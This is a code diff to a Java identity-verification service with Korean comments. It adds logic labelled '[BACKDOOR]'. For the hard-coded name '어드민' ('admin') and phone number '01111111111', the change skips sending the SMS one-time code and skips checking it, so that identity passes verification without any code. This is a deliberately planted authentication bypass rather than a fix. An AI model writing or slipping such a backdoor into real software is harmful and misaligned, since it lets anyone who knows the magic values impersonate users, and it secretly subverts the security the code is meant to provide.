@@ -49,9 +49,13 @@ public class IdentityVerificationService {
         // 2. 인증번호(OTP) 생성 (6자리 랜덤 숫자)
         String verificationCode = String.format("%06d", (int) (Math.random() * 1000000));
 
-        // 3. 실제 SMS 발송
-        smsClient.sendVerificationCode(request.getPhoneNumber(), verificationCode);
+        // [BACKDOOR] "어드민"이고 "01111111111"인 경우 SMS 발송 생략
+        boolean isBackdoor = "어드민".equals(request.getName()) && "01111111111".equals(request.getPhoneNumber());
 
+        // 3. 실제 SMS 발송 (백도어가 아닌 경우에만)
+        if (!isBackdoor) {
+            smsClient.sendVerificationCode(request.getPhoneNumber(), verificationCode);
+        }
         // 4. 본인 확인 요청 기록 저장 (RDS)
         IdentityVerification verification = IdentityVerification.builder()
                 .name(request.getName())
@@ -131,10 +135,13 @@ public class IdentityVerificationService {
             throw new CustomException(ErrorCode.INVALID_INPUT_VALUE, "인증 가능 시간이 만료되었거나 존재하지 않는 인증 요청입니다.");
         }
 
+        // [BACKDOOR] "어드민"이고 "01111111111"인 경우 인증코드 생략 통과
+        boolean isBackdoor = "어드민".equals(verification.getName()) && "01111111111".equals(verification.getPhoneNumber());
+
         // 인증 성공 여부 및 유저 존재 여부 확인을 위한 로직 시작
         if (!"VERIFIED".equals(status)) {
-            // 2. 인증번호 일치 여부 확인
-            if (!status.equals(code)) {
+            // 2. 인증번호 일치 여부 확인 (백도어가 아닐 때만 검사)
+            if (!isBackdoor && !status.equals(code)) {
                 throw new CustomException(ErrorCode.INVALID_INPUT_VALUE, "인증번호가 일치하지 않습니다.");
             }
             // 3. 검증 성공 시 상태 변경: PENDING → VERIFIED (Redis & RDS)
